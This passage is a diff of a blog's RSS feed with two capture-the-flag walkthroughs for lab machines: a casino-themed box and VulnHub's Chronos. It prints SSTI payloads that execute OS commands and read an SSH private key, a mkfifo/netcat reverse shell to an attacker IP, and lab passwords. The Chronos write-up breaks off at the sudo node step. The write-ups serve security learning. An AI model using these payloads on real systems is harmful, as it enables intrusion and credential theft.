+<p>A common trick is to check for source maps. Appending <code>.map</code> to the filename exposed the original source.</p>
+<p><img alt="Source Map" loading="lazy" src="/images/hsm/casino/app_min_js_map.png"></p>
+<p>Inside the source map I found the original file:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>src/api/roomVerification.js
+</span></span></code></pre></div><p><img alt="roomVerification.js" loading="lazy" src="/images/hsm/casino/roomverf_js.png"></p>
+<p>The JavaScript disclosed an API endpoint responsible for verifying room information.</p>
+<p><img alt="API Path" loading="lazy" src="/images/hsm/casino/found_api_path.png"></p>
+<p>Requesting the endpoint returned information about every occupied room.</p>
+<p><img alt="API Response" loading="lazy" src="/images/hsm/casino/curl_api.png"></p>
+<p>One of the returned entries was:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>{
+</span></span><span style="display:flex;"><span>  &#34;checkout&#34;: &#34;2026-08-19&#34;,
+</span></span><span style="display:flex;"><span>  &#34;guest_name&#34;: &#34;Lewis&#34;,
+</span></span><span style="display:flex;"><span>  &#34;id&#34;: 29,
+</span></span><span style="display:flex;"><span>  &#34;room_number&#34;: 232,
+</span></span><span style="display:flex;"><span>  &#34;status&#34;: &#34;occupied&#34;,
+</span></span><span style="display:flex;"><span>  &#34;tier&#34;: &#34;VIP Premium&#34;
+</span></span><span style="display:flex;"><span>}
+</span></span></code></pre></div><p>Using one of the exposed room records successfully authenticated me to the application.</p>
+<p><img alt="Logged in as Lewis" loading="lazy" src="/images/hsm/casino/log_as_lewis.png"></p>
+<hr>
+<h4 id="profile-page">Profile Page</h4>
+<p>After authentication only two features were available:</p>
+<ul>
+<li>Profile</li>
+<li>Logout</li>
+</ul>
+<p>The profile page allowed modification of the <strong>Preferred Display Name / Nickname</strong>.</p>
+<p><img alt="Profile Page" loading="lazy" src="/images/hsm/casino/profile_page.png"></p>
+<p>Since the value was reflected back to the application, I tested for Server-Side Template Injection.</p>
+<p>My first payload was the classic arithmetic test:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-jinja" data-lang="jinja"><span style="display:flex;"><span><span style="color:#75715e">{{</span><span style="color:#ae81ff">7</span><span style="color:#f92672">*</span><span style="color:#ae81ff">7</span><span style="color:#75715e">}}</span>
+</span></span></code></pre></div><p>The expression evaluated successfully.</p>
+<p><img alt="SSTI Test" loading="lazy" src="/images/hsm/casino/fam_paylod.png"></p>
+<hr>
+<h4 id="identifying-the-template-engine">Identifying the Template Engine</h4>
+<p><img alt="Template Engine" loading="lazy" src="/images/hsm/casino/checking_engine.png"></p>
+<p>To identify the template engine I used the following payload:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-jinja" data-lang="jinja"><span style="display:flex;"><span><span style="color:#75715e">{{</span><span style="color:#ae81ff">7</span><span style="color:#f92672">*</span><span style="color:#e6db74">&#39;7&#39;</span><span style="color:#75715e">}}</span>
+</span></span></code></pre></div><p>The response confirmed the application was using <strong>Twig/Jinja-style</strong> template rendering.</p>
+<p><img alt="Detect Twig" loading="lazy" src="/images/hsm/casino/twig.png"></p>
+<p>This meant arbitrary Python object traversal was possible.</p>
+<hr>
+<h2 id="initial-access">Initial Access</h2>
+<h3 id="ssti-remote-code-execution">SSTI Remote Code Execution</h3>
+<p>Using the SSTI vulnerability, I executed operating system commands directly from the template.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-jinja" data-lang="jinja"><span style="display:flex;"><span><span style="color:#75715e">{{</span> request.application.__globals__.__builtins__.__import__<span style="color:#f92672">(</span><span style="color:#e6db74">&#39;os&#39;</span><span style="color:#f92672">)</span>.popen<span style="color:#f92672">(</span><span style="color:#e6db74">&#39;id&#39;</span><span style="color:#f92672">)</span>.read<span style="color:#f92672">()</span> <span style="color:#75715e">}}</span>
+</span></span></code></pre></div><p>The command executed successfully.</p>
+<p><img alt="Command Execution" loading="lazy" src="/images/hsm/casino/id.png"></p>
+<p>I then checked which utilities were available.</p>
+<p>Finding <strong>curl</strong>:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-jinja" data-lang="jinja"><span style="display:flex;"><span><span style="color:#75715e">{{</span> request.application.__globals__.__builtins__.__import__<span style="color:#f92672">(</span><span style="color:#e6db74">&#39;os&#39;</span><span style="color:#f92672">)</span>.popen<span style="color:#f92672">(</span><span style="color:#e6db74">&#39;which curl&#39;</span><span style="color:#f92672">)</span>.read<span style="color:#f92672">()</span> <span style="color:#75715e">}}</span>
+</span></span></code></pre></div><p><img alt="curl" loading="lazy" src="/images/hsm/casino/found_curl.png"></p>
+<p>Finding <strong>bash</strong>:</p>
+<p><img alt="bash" loading="lazy" src="/images/hsm/casino/found_bash.png"></p>
+<p>Enumerating local users:</p>
+<p><img alt="Users" loading="lazy" src="/images/hsm/casino/usrs.png"></p>
+<p>The filesystem layout strongly suggested the application was running inside a Docker container.</p>
+<p><img alt="Docker" loading="lazy" src="/images/hsm/casino/docker_env.png"></p>
+<p>The user <strong>george</strong> possessed an SSH private key while <strong>david</strong> did not, so I read George&rsquo;s key through the SSTI vulnerability.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-jinja" data-lang="jinja"><span style="display:flex;"><span><span style="color:#75715e">{{</span> request.application.__globals__.__builtins__.__import__<span style="color:#f92672">(</span><span style="color:#e6db74">&#39;os&#39;</span><span style="color:#f92672">)</span>.popen<span style="color:#f92672">(</span><span style="color:#e6db74">&#39;cat /home/george/.ssh/id_rsa&#39;</span><span style="color:#f92672">)</span>.read<span style="color:#f92672">()</span> <span style="color:#75715e">}}</span>
+</span></span></code></pre></div><p><img alt="George SSH Key" loading="lazy" src="/images/hsm/casino/ssh_key_george.png"></p>
+<p>The recovered key did not authenticate on port <strong>22</strong>, but it successfully logged into the SSH service listening on <strong>2222</strong>.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ssh -i id_rsa george@10.0.31.196 -p <span style="color:#ae81ff">2222</span>
+</span></span></code></pre></div><p><img alt="SSH George" loading="lazy" src="/images/hsm/casino/ssh_george.png"></p>
+<p>Initial access was successfully obtained as <strong>george</strong>.</p>
+<hr>
+<p>After obtaining a shell I performed local enumeration.</p>
+<h3 id="current-user">Current User</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>george
+</span></span></code></pre></div><h3 id="sudo-permissions">Sudo Permissions</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo -l
+</span></span></code></pre></div><p>George had no useful sudo permissions.</p>
+<p><img alt="George Sudo" loading="lazy" src="/images/hsm/casino/sudo_george.png"></p>
+<p>The user&rsquo;s shell history was readable.</p>
+<p>Inspecting <code>.bash_history</code> revealed credentials belonging to <strong>david</strong>.</p>
+<p><img alt="George History" loading="lazy" src="/images/hsm/casino/george_hist.png"></p>
+<p>Switching users:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>su david
+</span></span></code></pre></div><p><img alt="su david" loading="lazy" src="/images/hsm/casino/su_david.png"></p>
+<p>I also noticed references to MySQL commands inside the history, but the MySQL client was not installed on the container.</p>
+<p><img alt="No MySQL" loading="lazy" src="/images/hsm/casino/no_mysql.png"></p>
+<p>Checking sudo again showed no privileges.</p>
+<p><img alt="David Sudo" loading="lazy" src="/images/hsm/casino/sudo_david.png"></p>
+<hr>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<h3 id="reading-log-files">Reading Log Files</h3>
+<p>Although <strong>david</strong> had no sudo rights, he belonged to the <strong>adm</strong> group.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>id
+</span></span></code></pre></div><p>Membership in this group allows reading various system log files.</p>
+<p><img alt="adm Group" loading="lazy" src="/images/hsm/casino/adm_group.png"></p>
+<p>While reviewing the logs, I found the root password stored inside <code>provisioning.log</code>.</p>
+<p><img alt="Root Password" loading="lazy" src="/images/hsm/casino/found_root_password.png"></p>
+<p>Using the recovered password:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>su root
+</span></span></code></pre></div><p><img alt="Root Shell" loading="lazy" src="/images/hsm/casino/su_root.png"></p>
+<hr>
+<h2 id="root">Root</h2>
+<p>After switching to the root account I verified my privileges.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>id
+</span></span><span style="display:flex;"><span>whoami
+</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>uid=0(root) gid=0(root) groups=0(root)
+</span></span></code></pre></div><p>Navigating to <code>/root</code> revealed the final flag.</p>
+<p><img alt="Root Flag" loading="lazy" src="/images/hsm/casino/root_flag.png"></p>
+<p>The machine was successfully compromised.</p>
+<hr>
+<h2 id="credentials">Credentials</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>george : SSH Private Key
+</span></span><span style="display:flex;"><span>david  : DavidPass2026!#
+</span></span><span style="display:flex;"><span>root   : R3s0rt_Sup3r_S3cr3t_R00t_2026!
+</span></span></code></pre></div><hr>
+<h2 id="flags">Flags</h2>
+<h3 id="user">User</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>HSM{g30rg3_n33ds_b3tt3r_ssh_k3y_p3rms}
+</span></span></code></pre></div><h3 id="root-1">Root</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>HSM{r3s0rt_w1f1_c0mpete_syst3m_pwn3d!}
+</span></span></code></pre></div><hr>
+<h2 id="attack-path">Attack Path</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Port Scan
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>JavaScript Enumeration
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Source Map Disclosure (.map Exposure)
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Information Disclosure (Hidden Room Verification API)
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Broken Authentication / Insecure Guest Verification
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Server-Side Template Injection (SSTI)
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Remote Code Execution (RCE)
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Sensitive Data Exposure (George&#39;s SSH Private Key)
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>SSH Access (Port 2222)
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Credential Exposure (.bash_history)
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Lateral Movement (george → david)
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Insecure Group Membership (adm)
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Sensitive Data Exposure (Root Password in provisioning.log)
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Privilege Escalation (su root)
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Root
+</span></span></code></pre></div><hr>
+<h2 id="references">References</h2>
+<ul>
+<li><a href="https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/Server%20Side%20Template%20Injection">PayloadsAllTheThings – Server-Side Template Injection</a></li>
+<li><a href="https://portswigger.net/web-security/server-side-template-injection">PortSwigger – Server-Side Template Injection</a></li>
+<li><a href="https://book.hacktricks.wiki/en/pentesting-web/ssti-server-side-template-injection/index.html">HackTricks – Server-Side Template Injection</a></li>
+</ul>
+]]></content:encoded>
     </item>
-    
     <item>
       <title>Chronos - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/vulnhub/chronos/</link>
       <pubDate>Sun, 19 Jul 2026 00:00:00 +0000</pubDate>
-      
       <guid>https://nvru.github.io/walkthrough/vulnhub/chronos/</guid>
-      
-      <description>&lt;h2 id=&#34;chronos---walkthrough&#34;&gt;Chronos - Walkthrough&lt;/h2&gt;
-&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;Attacker IP:&lt;/strong&gt; &lt;code&gt;10.151.249.142&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Target Machine IP:&lt;/strong&gt; &lt;code&gt;10.151.249.111&lt;/code&gt;&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;The objective was to enumerate the target, identify exposed services, gain initial access through a &lt;strong&gt;command injection vulnerability&lt;/strong&gt;, and escalate privileges by exploiting a vulnerable &lt;strong&gt;express-fileupload&lt;/strong&gt; application running on an internal service.&lt;/p&gt;
-&lt;p&gt;&lt;img src=&#34;https://nvru.github.io/images/vulnhub/chronos/vm.png&#34; alt=&#34;Machine information&#34;&gt;&lt;/p&gt;
-&lt;hr&gt;
-&lt;h2 id=&#34;port-scanning&#34;&gt;Port Scanning&lt;/h2&gt;
-&lt;h3 id=&#34;rustscan&#34;&gt;RustScan&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;rustscan -a 10.151.249.111
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h3 id=&#34;results&#34;&gt;Results&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;Open 10.151.249.111:22
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;Open 10.151.249.111:80
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;Open 10.151.249.111:8000
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;To gather additional information, I performed a full Nmap scan.&lt;/p&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;sudo nmap -sSCV -A -p22,80,3306,8080 -oN nmap/ports 10.151.249.111
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h3 id=&#34;nmap-output&#34;&gt;Nmap Output&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;Starting Nmap 7.99 ( https://nmap.org ) at 2026-05-26 00:07 +0200
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;Nmap scan report for 10.151.249.111
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;Host is up (0.00030s latency).
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;PORT     STATE  SERVICE    VERSION
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;22/tcp   open   ssh        OpenSSH 7.6p1 Ubuntu 4ubuntu0.3
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;80/tcp   open   http       Apache httpd 2.4.29 ((Ubuntu))
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;3306/tcp closed mysql
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;8080/tcp closed http-proxy
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;Service Info: OS: Linux
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;Only SSH and Apache were publicly accessible, so web enumeration became the next step.&lt;/p&gt;</description>
-      
+      <description>Walkthrough for the Chronos machine.</description>
+      <content:encoded><![CDATA[<h2 id="chronos---walkthrough">Chronos - Walkthrough</h2>
+<h2 id="overview">Overview</h2>
+<ul>
+<li><strong>Attacker IP:</strong> <code>10.151.249.142</code></li>
+<li><strong>Target Machine IP:</strong> <code>10.151.249.111</code></li>
+</ul>
+<p>The objective was to enumerate the target, identify exposed services, gain initial access through a <strong>command injection vulnerability</strong>, and escalate privileges by exploiting a vulnerable <strong>express-fileupload</strong> application running on an internal service.</p>
+<p><img alt="Machine information" loading="lazy" src="/images/vulnhub/chronos/vm.png"></p>
+<hr>
+<h2 id="port-scanning">Port Scanning</h2>
+<h3 id="rustscan">RustScan</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>rustscan -a 10.151.249.111
+</span></span></code></pre></div><h3 id="results">Results</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Open 10.151.249.111:22
+</span></span><span style="display:flex;"><span>Open 10.151.249.111:80
+</span></span><span style="display:flex;"><span>Open 10.151.249.111:8000
+</span></span></code></pre></div><p>To gather additional information, I performed a full Nmap scan.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo nmap -sSCV -A -p22,80,3306,8080 -oN nmap/ports 10.151.249.111
+</span></span></code></pre></div><h3 id="nmap-output">Nmap Output</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Starting Nmap 7.99 ( https://nmap.org ) at 2026-05-26 00:07 +0200
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>Nmap scan report for 10.151.249.111
+</span></span><span style="display:flex;"><span>Host is up (0.00030s latency).
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>PORT     STATE  SERVICE    VERSION
+</span></span><span style="display:flex;"><span>22/tcp   open   ssh        OpenSSH 7.6p1 Ubuntu 4ubuntu0.3
+</span></span><span style="display:flex;"><span>80/tcp   open   http       Apache httpd 2.4.29 ((Ubuntu))
+</span></span><span style="display:flex;"><span>3306/tcp closed mysql
+</span></span><span style="display:flex;"><span>8080/tcp closed http-proxy
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>Service Info: OS: Linux
+</span></span></code></pre></div><p>Only SSH and Apache were publicly accessible, so web enumeration became the next step.</p>
+<hr>
+<h2 id="enumeration">Enumeration</h2>
+<h2 id="apache-web-server">Apache Web Server</h2>
+<p>Browsing to the web server initially displayed a simple page showing only the text <strong>&ldquo;Chronos&rdquo;</strong> in a custom font.</p>
+<p><img alt="Http" loading="lazy" src="/images/vulnhub/chronos/http.png"></p>
+<p>Viewing the page source revealed an interesting virtual host:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>chrono.local
+</span></span></code></pre></div><p>After adding the hostname to my <code>/etc/hosts</code> file, the website changed and loaded the actual application. This page displayed the current date and time.</p>
+<p>Inspecting the browser&rsquo;s <strong>Developer Tools</strong> showed that the application retrieved the time using the following endpoint:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>/date?format=base58
+</span></span></code></pre></div><p>The <code>format</code> parameter immediately stood out because its value appeared to be passed directly to the backend without proper validation, making it a good candidate for command injection testing.</p>
+<hr>
+<h2 id="command-injection">Command Injection</h2>
+<p>To verify my suspicion, I began testing the <code>format</code> parameter with simple command injection payloads. The application executed the supplied commands, confirming the vulnerability.</p>
+<p>After confirming code execution, I attempted to obtain a reverse shell. A standard Netcat payload failed, likely because the target&rsquo;s version of <code>nc</code> did not support the required options.</p>
+<p>I then switched to the classic <code>mkfifo</code> reverse shell payload.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>rm /tmp/f; mkfifo /tmp/f; cat /tmp/f | sh -i 2&gt;&amp;<span style="color:#ae81ff">1</span> | nc 10.151.249.142 <span style="color:#ae81ff">9001</span> &gt;/tmp/f
+</span></span></code></pre></div><p>This payload successfully connected back to my listener and provided a shell as the <code>www-data</code> user.</p>
+<hr>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<h3 id="www-data--imera">www-data → imera</h3>
+<p>Checking sudo permissions showed that <code>www-data</code> had no useful privileges.</p>
+<p>While enumerating the system, I noticed a service listening only on localhost.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>127.0.0.1:8080
+</span></span></code></pre></div><p>I forwarded the port to my attacking machine using <code>socat</code>.</p>
+<p><img alt="Port Forwarding" loading="lazy" src="/images/vulnhub/chronos/socat.png"></p>
+<p>After opening the forwarded port in the browser, the page simply displayed:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Coming Soon...
+</span></span></code></pre></div><p><img alt="Coming Soon" loading="lazy" src="/images/vulnhub/chronos/co_soon.png"></p>
+<p>Searching the filesystem for this string quickly located the application&rsquo;s source code.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>grep -R <span style="color:#e6db74">&#34;Coming Soon&#34;</span> /opt
+</span></span></code></pre></div><p><img alt="Searching /opt" loading="lazy" src="/images/vulnhub/chronos/opt.png"></p>
+<p>The search pointed to an <code>index.js</code> file.</p>
+<p>Inspecting it revealed the application was using the vulnerable <strong>express-fileupload</strong> package.</p>
+<p><img alt="Application Source" loading="lazy" src="/images/vulnhub/chronos/serv_js.png"></p>
+<p>Searching for public exploits led to a known exploit for this vulnerable version.</p>
+<p><img alt="Exploit Reference" loading="lazy" src="/images/vulnhub/chronos/exp_git.png"></p>
+<p>Executing the exploit successfully provided a shell as <strong>imera</strong>.</p>
+<p><img alt="Shell as imera" loading="lazy" src="/images/vulnhub/chronos/rev_imera.png"></p>
+<hr>
+<h3 id="stabilizing-the-shell">Stabilizing the Shell</h3>
+<p>To obtain a fully interactive shell, I upgraded the TTY.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>python3 -c <span style="color:#e6db74">&#34;import pty; pty.spawn(&#39;/bin/bash&#39;)&#34;</span>
+</span></span></code></pre></div><p>After backgrounding the shell:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>stty raw -echo; fg
+</span></span><span style="display:flex;"><span>export TERM<span style="color:#f92672">=</span>xterm
+</span></span></code></pre></div><p>To maintain persistent access, I added my public SSH key.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>mkdir ~/.ssh
+</span></span><span style="display:flex;"><span>vi ~/.ssh/authorized_keys
+</span></span></code></pre></div><p>I was then able to connect directly through SSH.</p>
+<p><img alt="SSH as imera" loading="lazy" src="/images/vulnhub/chronos/ssh_imera.png"></p>
+<hr>
+<h3 id="imera--root">imera → root</h3>
+<p>After obtaining access as <code>imera</code>, I checked the user&rsquo;s sudo permissions.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo -l
+</span></span></code></pre></div><p>The output showed that <code>imera</code> could execute both <code>node</code> and <code>npm</code> as <strong>root</strong> without requiring a password.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>(ALL) NOPASSWD: /usr/local/bin/npm *
+</span></span><span style="display:flex;"><span>(ALL) NOPASSWD: /usr/local/bin/node *
+</span></span></code></pre></div><p>Since <code>node</code> can execute arbitrary JavaScript code, this effectively allows arbitrary command execution as the root user.</p>
